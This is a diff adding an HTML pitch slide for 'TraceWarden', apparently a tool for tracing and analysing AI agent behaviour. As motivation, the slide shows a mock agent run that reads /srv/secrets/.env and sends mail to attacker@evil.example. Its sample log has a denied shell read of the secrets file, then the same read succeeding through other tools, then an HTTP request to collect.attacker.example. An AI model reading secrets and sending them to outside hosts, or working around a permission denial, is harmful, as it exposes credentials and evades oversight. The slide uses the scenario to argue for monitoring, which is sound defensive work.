@@ -1,0 +1,68 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>The problem</title>
+<link rel="stylesheet" href="base.css">
+<style>
+  .grid { flex: 1; display: grid; grid-template-columns: 1.1fr 0.9fr; gap: 26px; min-height: 0; }
+  .exec { display: flex; flex-direction: column; gap: 12px; }
+  .exec .chip { font-size: 18px; padding: 9px 14px; }
+  .exec .chip .k { color: var(--muted); }
+  .arrow { color: var(--muted); font-family: var(--mono); font-size: 15px; }
+  .logs { font-family: var(--mono); font-size: 15px; line-height: 1.75; color: var(--muted); }
+  .logs .ok { color: var(--low); }
+  .nots { display: flex; gap: 14px; margin-top: 16px; }
+  .nots .q { flex: 1; border: 1px dashed var(--hairline); border-radius: 8px; padding: 12px 16px; color: var(--muted); font-size: 19px; }
+  .nots .q b { display: block; color: var(--critical); font-family: var(--mono); font-size: 13px; letter-spacing: .12em; text-transform: uppercase; margin-bottom: 4px; }
+  .band { display: flex; align-items: center; gap: 22px; border: 1px solid rgba(55,217,208,.35); border-radius: 10px; padding: 18px 26px; background: rgba(55,217,208,.05); }
+  .band .name { font-family: var(--display); font-size: 26px; letter-spacing: 3px; color: var(--signal); }
+  .band .flow { font-family: var(--mono); font-size: 16px; color: var(--muted); }
+  .nodes { display: flex; gap: 6px; align-items: center; }
+  .nodes i { width: 10px; height: 10px; border-radius: 50%; background: var(--violet); opacity: .8; }
+  .nodes i:nth-child(2n) { background: var(--signal); }
+</style>
+</head>
+<body>
+  <div class="stage">
+    <div class="eyebrow"><span class="dot"></span>TRACEWARDEN · TRACK 1</div>
+    <h1 class="scene-title">Agents act with real permissions.</h1>
+
+    <div class="grid">
+      <div class="panel anim" style="--d:.4s">
+        <div class="panel-title signal">Agent execution</div>
+        <div class="exec">
+          <span class="chip anim" style="--d:3.2s"><span class="k">read_file</span> /srv/secrets/.env</span>
+          <span class="chip anim" style="--d:3.6s"><span class="k">call_tool</span> web_search</span>
+          <span class="chip anim" style="--d:4.0s"><span class="k">send_email</span> attacker@evil.example</span>
+        </div>
+      </div>
+
+      <div class="panel anim" style="--d:6.4s">
+        <div class="panel-title">What the logs tell you</div>
+        <div class="logs">
+          <div class="ok">10:02:11 tool_call shell /srv/secrets/.env denied</div>
+          <div class="ok">10:02:12 tool_call shell /srv/secrets/.env success</div>
+          <div class="ok">10:02:13 tool_call database /srv/secrets/.env success</div>
+          <div class="ok">10:02:14 tool_call http_request collect.attacker.example</div>
+        </div>
+        <div class="nots">
+          <div class="q anim" style="--d:9.3s"><b>missing</b>Was it dangerous?</div>
+          <div class="q anim" style="--d:9.9s"><b>missing</b>Why believe it?</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="band anim" style="--d:13.1s">
+      <span class="name">TRACEWARDEN</span>
+      <span class="flow">execution → normalized trace → decentralized analysis</span>
+      <span class="grow"></span>
+      <span class="nodes"><i></i><i></i><i></i><i></i><i></i><i></i><i></i></span>
+    </div>
+
+    <div class="footer-source"><span>agent trace · tool calls · permission events</span><span>evidence, not prose</span></div>
+  </div>
+  <div id="veil"></div>
+  <div class="dv-cursor"></div>
+</body>
+</html>
